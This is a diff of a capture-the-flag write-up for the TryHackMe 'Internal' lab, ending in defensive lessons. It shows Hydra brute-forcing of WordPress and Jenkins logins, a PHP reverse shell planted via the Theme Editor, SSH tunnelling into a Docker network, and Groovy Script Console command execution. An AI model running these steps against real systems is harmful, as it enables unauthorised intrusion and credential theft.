@@ -1,4 +1,4 @@
-# THM — Internal
+# THM: Internal
 
 ```
 ██╗███╗   ██╗████████╗███████╗██████╗ ███╗   ██╗ █████╗ ██╗
@@ -34,7 +34,7 @@
 
 ## Progress Checklist
 
-- [x] Port scan — 22 (SSH), 80 (HTTP, Apache default page)
+- [x] Port scan: 22 (SSH), 80 (HTTP, Apache default page)
 - [x] feroxbuster against port 80 → `/blog/` (WordPress 5.4.2), `/phpmyadmin/`
 - [x] Added `internal.thm` to `/etc/hosts`
 - [x] WPScan enumerated WordPress user: `admin`
@@ -69,13 +69,13 @@
 
 ## TL;DR
 
-An Apache default page hides a WordPress 5.4.2 install at `/blog/`. WPScan finds the `admin` username, Hydra cracks the password, and WordPress's own Theme Editor becomes the shell vector — editing `404.php` in place sidesteps the upload filter entirely, since the editor writes straight to disk and any extension restriction only applies to the upload form. That lands a `www-data` shell. A plaintext credentials file in `/opt` hands over SSH access as `aubreanna`, and from there a text file in her home directory reveals a Jenkins instance running inside a Docker container, reachable only on the container's internal IP. SSH local port forwarding exposes it, Hydra cracks the Jenkins login, and the built-in Groovy Script Console gives code execution as the `jenkins` user — which is enough to read a plaintext root password left behind in the container's `/opt`.
+An Apache default page hides a WordPress 5.4.2 install at `/blog/`. WPScan finds the `admin` username, Hydra cracks the password, and WordPress's own Theme Editor becomes the shell vector: editing `404.php` in place sidesteps the upload filter entirely, since the editor writes straight to disk and any extension restriction only applies to the upload form. That lands a `www-data` shell. A plaintext credentials file in `/opt` hands over SSH access as `aubreanna`, and from there a text file in her home directory reveals a Jenkins instance running inside a Docker container, reachable only on the container's internal IP. SSH local port forwarding exposes it, Hydra cracks the Jenkins login, and the built-in Groovy Script Console gives code execution as the `jenkins` user, which is enough to read a plaintext root password left behind in the container's `/opt`.
 
 ---
 
 ## Introduction
 
-Internal is a multi-stage "black box" box that chains a web app foothold into an internal-network pivot. The name is accurate: the real target isn't the WordPress install at all, it's a Jenkins instance that was never meant to be reachable from outside the host — it's bound to a Docker bridge address that only exists on the box itself.
+Internal is a multi-stage "black box" box that chains a web app foothold into an internal-network pivot. The name is accurate: the real target isn't the WordPress install at all, it's a Jenkins instance that was never meant to be reachable from outside the host: it's bound to a Docker bridge address that only exists on the box itself.
 
 The room rewards methodical enumeration at every stage rather than any single clever exploit: a directory scan that doesn't stop at the Apache default page, a `grep` through world-readable files after each foothold, and recognizing `docker0` in `ifconfig`/`ip a` output as a sign there's a second network to go looking in.
 
@@ -96,9 +96,9 @@ PORT   STATE SERVICE REASON  VERSION
 |_http-title: Apache2 Ubuntu Default Page: It works
 ```
 
-Two ports. The HTTP title gives away nothing — it's the stock Apache placeholder page. That's a cue to enumerate harder, not a sign the box is empty.
+Two ports. The HTTP title gives away nothing: it's the stock Apache placeholder page. That's a cue to enumerate harder, not a sign the box is empty.
 
-### Web Recon — Port 80
+### Web Recon: Port 80
 
 ```bash
 feroxbuster -u http://10.49.147.221 \
@@ -115,7 +115,7 @@ feroxbuster -u http://10.49.147.221 \
 200  GET  http://10.49.147.221/blog/wp-login.php
 ```
 
-The default page was a decoy. `/blog/` is a live WordPress 5.4.2 install, `/wordpress/` redirects into it, and `/phpmyadmin/` is sitting there too (never exploited directly — WordPress was the faster path).
+The default page was a decoy. `/blog/` is a live WordPress 5.4.2 install, `/wordpress/` redirects into it, and `/phpmyadmin/` is sitting there too (never exploited directly; WordPress was the faster path).
 
 Added the virtual host to `/etc/hosts` since WordPress redirects to `internal.thm` internally:
 
@@ -139,13 +139,13 @@ wpscan --url http://internal.thm/blog \
 [+] user 'admin' found
 ```
 
-One confirmed username: `admin`. No plugin-based vulnerabilities worth chasing — the login itself is the path in.
+One confirmed username: `admin`. No plugin-based vulnerabilities worth chasing: the login itself is the path in.
 
 ---
 
 ## Foothold
 
-### Credential Brute Force — WordPress Login
+### Credential Brute Force: WordPress Login
 
 ```bash
 hydra -l admin -P /usr/share/wordlists/rockyou.txt \
@@ -171,7 +171,7 @@ Logged into `/blog/wp-admin` with `admin:my2boys`. Direct file upload is blocked
 php-reverse-shell.php — Sorry, this file type is not permitted for security reasons.
 ```
 
-Renaming to `.php5` and `.php.html` wasn't tried past a couple of attempts — the **Appearance → Theme Editor** sidesteps the upload filter entirely, since it writes PHP straight to the theme directory on disk rather than going through any upload validation.
+Renaming to `.php5` and `.php.html` wasn't tried past a couple of attempts: the **Appearance → Theme Editor** sidesteps the upload filter entirely, since it writes PHP straight to the theme directory on disk rather than going through any upload validation.
 
 **Navigation:** `Appearance → Theme Editor → 404 Template (404.php)`
 
@@ -188,9 +188,9 @@ $port = 4444;
 nc -lvnp 4444
 ```
 
-### Rabbit Hole — Wrong Trigger URL
+### Rabbit Hole: Wrong Trigger URL
 
-First attempt to trigger it was `http://internal.thm/blog/404.php`, which just returns WordPress's own 404 page — no code execution. WordPress intercepts the request and renders its 404 template through its own routing before the raw file content is ever touched that way.
+First attempt to trigger it was `http://internal.thm/blog/404.php`, which just returns WordPress's own 404 page, no code execution. WordPress intercepts the request and renders its 404 template through its own routing before the raw file content is ever touched that way.
 
 The theme file has to be hit directly on disk, bypassing WordPress's router entirely:
 
@@ -235,7 +235,7 @@ Aubreanna needed these credentials for something later.  Let her know you have t
 aubreanna:bubb13guM!@#123
 ```
 
-World-readable credentials sitting in `/opt` — the second foothold, handed over for free.
+World-readable credentials sitting in `/opt`: the second foothold, handed over for free.
 
 ---
 
@@ -264,7 +264,7 @@ cat ~/.bash_history
 # reset / clear / id / ls / clear / curl -s -o /dev/null -w "%{http_code}\n" http://localhost:8080
 ```
 
-`sudo` and SUID are both dead ends. The bash history is the tell — something's being probed on `localhost:8080`.
+`sudo` and SUID are both dead ends. The bash history is the tell: something's being probed on `localhost:8080`.
 
 ```bash
 grep -ri jenkins /home/aubreanna /opt /var 2>/dev/null
@@ -279,13 +279,13 @@ ss -tlnp | grep 8080
 # LISTEN  0  128  127.0.0.1:8080  0.0.0.0:*
 ```
 
-`172.17.0.2` is a Docker bridge address — `docker0` showed up in the SSH login banner (`IP address for docker0: 172.17.0.1`) too. Jenkins is running inside a container, and something is already forwarding `127.0.0.1:8080` toward it on the host — but that local binding is occupied, so a fresh local port is needed to reach it as the attacker.
+`172.17.0.2` is a Docker bridge address: `docker0` showed up in the SSH login banner (`IP address for docker0: 172.17.0.1`) too. Jenkins is running inside a container, and something is already forwarding `127.0.0.1:8080` toward it on the host, but that local binding is occupied, so a fresh local port is needed to reach it as the attacker.
 
 ---
 
 ## Exploitation
 
-### Step 1 — Tunnel to Jenkins
+### Step 1: Tunnel to Jenkins
 
 ```bash
 ssh -fN -L 8080:172.17.0.2:8080 aubreanna@internal.thm
@@ -309,7 +309,7 @@ curl -s -o /dev/null -w "%{http_code}\n" http://localhost:8081
 
 Jenkins is up and reachable through the tunnel.
 
-### Step 2 — Brute Force Jenkins Login
+### Step 2: Brute Force Jenkins Login
 
 ```bash
 hydra -l admin -P /usr/share/wordlists/rockyou.txt \
@@ -325,7 +325,7 @@ hydra -l admin -P /usr/share/wordlists/rockyou.txt \
 
 **Credentials:** `admin:spongebob`
 
-### Step 3 — Groovy Script Console RCE
+### Step 3: Groovy Script Console RCE
 
 **Navigation:** `Manage Jenkins → Script Console` (`/script`)
 
@@ -357,7 +357,7 @@ root:tr0ub13guM!@#123
 
 Root credentials, recovered without ever needing a full interactive shell inside the container.
 
-### Step 4 — Root
+### Step 4: Root
 
 ```bash
 ssh root@internal.thm
@@ -376,9 +376,9 @@ root@internal:~#
 
 **Direct file upload for the reverse shell:** Spent time trying `.php5` and `.php.html` extensions to get the upload form to accept the PHP reverse shell before switching to the Theme Editor, which bypasses the upload filter entirely by writing to disk directly.
 
-**Triggering the shell at `/blog/404.php`:** The intuitive URL for a "404 template" is to hit a page that returns a 404. That just renders WordPress's own 404 page through its router — no code runs. The theme file has to be requested directly from its path under `wp-content/themes/`, bypassing WordPress's request handling altogether.
+**Triggering the shell at `/blog/404.php`:** The intuitive URL for a "404 template" is to hit a page that returns a 404. That just renders WordPress's own 404 page through its router: no code runs. The theme file has to be requested directly from its path under `wp-content/themes/`, bypassing WordPress's request handling altogether.
 
-**Probing `localhost:8080` before the forward was properly set up:** Got a `403` and briefly treated it as a trap or honeypot rather than confirmation that something real (Jenkins) was listening behind it. Pivoted to systematic privesc enumeration first, which is how the `jenkins.txt` hint got found — then came back to the port with more context.
+**Probing `localhost:8080` before the forward was properly set up:** Got a `403` and briefly treated it as a trap or honeypot rather than confirmation that something real (Jenkins) was listening behind it. Pivoted to systematic privesc enumeration first, which is how the `jenkins.txt` hint got found, then came back to the port with more context.
 
 ---
 
@@ -395,11 +395,11 @@ root@internal:~#
 
 **WordPress admin panel reachable with password-only auth:** A brute-forceable admin password turned directly into a code-execution primitive via the Theme Editor. WordPress admin logins should sit behind MFA or at minimum an IP allowlist / rate limiting, and the Theme/Plugin Editor should be disabled in `wp-config.php` (`DISALLOW_FILE_EDIT`) on any production install.
 
-**Plaintext credentials in world-readable locations:** Both pivots in this box — `aubreanna`'s SSH password and the root password — were recovered from plaintext notes left in `/opt`, readable by any local user. Credentials belong in a secrets manager, never in a text file with default permissions.
+**Plaintext credentials in world-readable locations:** Both pivots in this box (`aubreanna`'s SSH password and the root password) were recovered from plaintext notes left in `/opt`, readable by any local user. Credentials belong in a secrets manager, never in a text file with default permissions.
 
 **Jenkins Script Console reachable with a weak password:** The Groovy console is, by design, full remote code execution for anyone who can authenticate. It should be disabled outright on anything but a locked-down admin workstation, and if it must stay enabled, Jenkins should enforce strong authentication and should not be reachable even from other containers on the same host without an explicit need.
 
-**Docker-internal services treated as implicitly trusted:** Jenkins was bound to a container-internal IP with no additional authentication expected because it "wasn't externally reachable." Any host-level compromise — exactly what happened here — erases that boundary instantly. Internal network segmentation should not substitute for authentication on the service itself.
+**Docker-internal services treated as implicitly trusted:** Jenkins was bound to a container-internal IP with no additional authentication expected because it "wasn't externally reachable." Any host-level compromise (exactly what happened here) erases that boundary instantly. Internal network segmentation should not substitute for authentication on the service itself.
 
 ---
 
@@ -413,11 +413,11 @@ The secondary pattern worth remembering: WordPress's Theme/Plugin Editor is func
 
 ## If I Did It Again
 
-Skip the CVE proof-of-concept attempt entirely — a 71-vulnerability-count WordPress version with a known admin username is a brute-force target first, not a research target. Go straight to Hydra against `wp-login.php`.
+Skip the CVE proof-of-concept attempt entirely: a 71-vulnerability-count WordPress version with a known admin username is a brute-force target first, not a research target. Go straight to Hydra against `wp-login.php`.
 
 Once in `wp-admin`, go straight for the Theme Editor instead of fighting the upload filter with extension tricks. It's faster and it's the intended path for any WordPress box with no active security plugin.
 
-For the Jenkins pivot, the moment `docker0` and a `172.17.x.x` reference show up anywhere — login banner, `.bash_history`, a stray text file — immediately `grep -ri` common internal-service keywords (`jenkins`, `gitlab`, `tomcat`, `portainer`) across the user's home and `/opt`/`/var` rather than guessing at ports. That's what actually surfaced the hint here, just later than it needed to.
+For the Jenkins pivot, the moment `docker0` and a `172.17.x.x` reference show up anywhere (login banner, `.bash_history`, a stray text file) immediately `grep -ri` common internal-service keywords (`jenkins`, `gitlab`, `tomcat`, `portainer`) across the user's home and `/opt`/`/var` rather than guessing at ports. That's what actually surfaced the hint here, just later than it needed to.
 
 ---
 
